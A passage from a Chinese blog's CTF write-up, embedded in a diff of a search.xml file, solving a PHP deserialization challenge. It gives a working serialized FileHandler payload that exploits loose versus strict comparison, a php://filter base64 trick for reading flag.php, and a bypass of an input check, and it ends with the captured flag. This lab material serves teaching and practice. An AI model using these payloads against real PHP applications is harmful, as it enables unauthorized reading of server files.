+
+2 === &quot;2&quot;
+false
+类型不同（整数 vs 字符串）
+
+
+2 == &quot;2&quot;
+true
+值相同（都会转换为数字2）
+
+
+利用思路需要构造一个反序列化 payload，使得：
+
+__destruct() 中 $this-&gt;op === &quot;2&quot; 返回 false（不修改 op 值）
+process() 中 $this-&gt;op == &quot;2&quot; 返回 true（执行 read 方法）
+
+Payload 构造方法一：使用整数类型的 opO:11:&quot;FileHandler&quot;:2:&#123;s:2:&quot;op&quot;;i:2;s:8:&quot;filename&quot;;s:8:&quot;flag.php&quot;;&#125;
+
+解释：
+
+O:11:&quot;FileHandler&quot;：反序列化为 FileHandler 对象
+s:2:&quot;op&quot;;i:2：设置 op 为整数 2（不是字符串 “2”）
+s:8:&quot;filename&quot;;s:8:&quot;flag.php&quot;：设置要读取的文件为 flag.php
+
+方法二：使用公共属性覆盖（无需前缀）由于代码直接访问 $this-&gt;op，我们可以使用公共属性名称，不需要 %00*%00 前缀：
+// 类中定义的是 protected $op// 但我们可以直接使用 &quot;op&quot; 创建公共属性O:11:&quot;FileHandler&quot;:2:&#123;s:2:&quot;op&quot;;i:2;s:8:&quot;filename&quot;;s:8:&quot;flag.php&quot;;&#125;
+
+原理：当反序列化时创建公共属性 $op，PHP 会优先访问公共属性。
+完整利用过程1. 发送 Payload?str=O:11:&quot;FileHandler&quot;:2:&#123;s:2:&quot;op&quot;;i:2;s:8:&quot;filename&quot;;s:8:&quot;flag.php&quot;;&#125;
+
+2. 执行流程反序列化 → 对象创建 → __destruct() 调用        ↓$this-&gt;op = 2 (整数)        ↓$this-&gt;op === &quot;2&quot; → false (严格比较失败)        ↓$this-&gt;content = &quot;&quot;        ↓process() 调用        ↓$this-&gt;op == &quot;2&quot; → true (非严格比较成功)        ↓read() 执行，读取 flag.php        ↓output() 输出文件内容
+
+3. 获取 Flag
+执行后并没有显示 flag 内容，说明文件没有直接输出flag,而是把flag设置在变量里可以把payload中的filename改为php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;flag.php,获得文件的base64编码
+
+
+
+然后解码得到flag
+
+
+技术要点总结1. PHP 反序列化属性访问优先级
+
+
+属性类型
+访问优先级
+序列化格式
+
+
+
+公共属性
+最高
+属性名
+
+
+protected
+次之
+\x00*\x00属性名
+
+
+private
+最低
+\x00类名\x00属性名
+
+
+2. 比较运算符差异// 严格比较（类型+值）$a === $b// 非严格比较（仅值）$a == $b
+
+3. is_valid 函数绕过function is_valid($s) &#123;    for($i = 0; $i &lt; strlen($s); $i++)        if(!(ord($s[$i]) &gt;= 32 &amp;&amp; ord($s[$i]) &lt;= 125))            return false;    return true;&#125;
+
+该函数只检查可打印 ASCII 字符（32-125），我的 payload 完全由可打印字符组成，因此可以顺利通过检查。
+Flagflag&#123;feff0449-1519-4e96-a316-c09b469eb5d6&#125;
+
+总结本题的核心在于比较运算符不一致导致的漏洞。通过巧妙构造反序列化 payload，利用整数和字符串的弱比较特性，成功绕过了 __destruct() 的限制，最终读取了 flag 文件。
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>反序列化</tag>
       </tags>
   </entry>
 </search>
